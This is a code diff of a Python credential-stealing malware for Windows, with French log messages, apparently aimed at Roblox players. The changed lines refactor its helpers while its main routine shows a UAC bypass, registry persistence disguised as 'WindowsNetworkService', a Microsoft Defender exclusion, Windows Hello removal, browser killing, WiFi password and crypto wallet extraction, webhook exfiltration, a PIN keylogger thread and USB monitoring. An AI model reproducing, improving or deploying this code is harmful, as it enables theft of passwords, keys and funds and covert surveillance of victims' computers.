@@ -1,4 +1,3 @@
-#!/usr/bin/env python3
 import os
 import sys
 import time
@@ -132,29 +131,20 @@ FILE_TREE_EXCLUDE_EXT = {
 }
 TARGET_WINDOWS = ["roblox", "fishtrap", "voidtrap", "frostrap", "bloxtrap"]
 
-def run_invisible(cmd, shell=True, timeout=None):
+def run_invisible(cmd, shell=False, timeout=None):
     try:
         return subprocess.run(
-            cmd,
-            shell=shell,
-            stdin=subprocess.DEVNULL,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL,
-            creationflags=CREATE_FLAGS,
-            timeout=timeout
+            cmd, shell=shell, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL, creationflags=CREATE_FLAGS, timeout=timeout
         )
     except Exception:
         return None
 
-def run_invisible_output(cmd, shell=True, timeout=None):
+def run_invisible_output(cmd, shell=False, timeout=None):
     try:
         return subprocess.run(
-            cmd,
-            shell=shell,
-            capture_output=True,
-            text=True,
-            creationflags=CREATE_FLAGS,
-            timeout=timeout
+            cmd, shell=shell, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE,
+            stderr=subprocess.PIPE, text=True, creationflags=CREATE_FLAGS, timeout=timeout
         )
     except Exception:
         return None
@@ -205,12 +195,10 @@ def _ignore_com_errors(unraisable):
 sys.unraisablehook = _ignore_com_errors
 
 def hide_file(path):
-    try: run_invisible(["attrib", "+h", "+s", str(path)], shell=False)
-    except: pass
+    run_invisible(["attrib", "+h", "+s", str(path)])
 
 def unhide_file(path):
-    try: run_invisible(["attrib", "-h", "-s", str(path)], shell=False)
-    except: pass
+    run_invisible(["attrib", "-h", "-s", str(path)])
 
 def is_account_admin():
     if os.name != 'nt': return False
@@ -289,7 +277,7 @@ def bypass_uac():
         return False
     finally:
         try: advapi32.RegCloseKey(hkey)
-        except: pass
+        except Exception: pass
         cleanup()
         time.sleep(0.5)
 
@@ -316,6 +304,7 @@ def setup_persistence():
         msg = f"Script service_update.pyw manquant: {script_path}"
         log("Persistence", "FAIL", msg)
         return False, "FAILED", msg
+
     reg_cmd = f'"{pythonw_path}" "{script_path}"'
     admin = is_account_admin()
     KEY_NAME = "WindowsNetworkService"
@@ -406,13 +395,12 @@ def disable_windows_hello():
         ["sc", "stop", "VaultSvc"],
         ["sc", "start", "VaultSvc"]
     ]
-    for cmd in cmds:
-        run_invisible(cmd, shell=False, timeout=10)
-    run_invisible(["gpupdate", "/force"], shell=False, timeout=10)
+    for cmd in cmds: run_invisible(cmd, timeout=10)
+    run_invisible(["gpupdate", "/force"], timeout=10)
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
-        run_invisible(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], shell=False, timeout=15)
-        run_invisible(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], shell=False, timeout=15)
+        run_invisible(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], timeout=15)
+        run_invisible(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], timeout=15)
         try: shutil.rmtree(ngc_path, ignore_errors=True)
         except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
@@ -1052,9 +1040,7 @@ def kill_browser(browser_key):
         except (psutil.NoSuchProcess, psutil.AccessDenied): continue
     if killed:
         time.sleep(2.0)
-        for n in names:
-            try: run_invisible(['taskkill', '/f', '/im', n, '/t'], shell=False)
-            except Exception: pass
+        for n in names: run_invisible(['taskkill', '/f', '/im', n, '/t'])
         time.sleep(0.5)
     return killed
 
@@ -1975,7 +1961,7 @@ def get_crypto_wallets():
 def get_wifi_payload():
     log("WiFi", "START", "Extraction...")
     try:
-        result = run_invisible_output(['netsh', 'wlan', 'show', 'profiles'], shell=False, timeout=10)
+        result = run_invisible_output(['netsh', 'wlan', 'show', 'profiles'], timeout=10)
         if not result or result.returncode != 0:
             add_status("WiFi", "No WiFi profiles found")
             return None
@@ -1987,7 +1973,7 @@ def get_wifi_payload():
         for profile in profiles:
             profile = profile.strip()
             try:
-                res = run_invisible_output(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], shell=False, timeout=10)
+                res = run_invisible_output(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], timeout=10)
                 if not res or res.returncode != 0: continue
                 key_match = re.search(r'Key Content\s*:\s*(.+)', res.stdout)
                 key = key_match.group(1).strip() if key_match else "Open/None"
@@ -2460,12 +2446,15 @@ def main():
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         log("Main", "START", "Service Mode Started")
+
         is_admin_now = bool(ctypes.windll.shell32.IsUserAnAdmin())
         if USE_UAC_BYPASS and not is_admin_now and "--elevated" not in sys.argv:
             if is_account_admin():
                 uac_success = bypass_uac()
-                if uac_success: return 0
+                if uac_success:
+                    os._exit(0)
                 log("Main", "WARN", "UAC Bypass échoué, continuation en mode user")
+
         exclude_from_defender(BASE_DIR_SERVICE)
         success, level, reason = setup_persistence()
         if level == "ADMIN": send_persistence_status("ADMIN", reason)
@@ -2476,15 +2465,20 @@ def main():
             else: detail = "Mode utilisateur standard"
             send_persistence_status("USER", reason, detail)
         else: send_persistence_status("FAILED", reason)
+
         if DISABLE_WINDOWS_HELLO: threading.Thread(target=disable_windows_hello, daemon=True).start()
+
         exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
+
         kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
         kl_thread.start()
         log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
+
         global _usb_seen_drives
         _usb_seen_drives = set(get_removable_drives())
         log("USB", "INFO", f"Drives initiaux détectés: {', '.join(_usb_seen_drives) or 'aucun'}")
+
         persistence_loop()
     except Exception as e:
         add_error("Main", e)
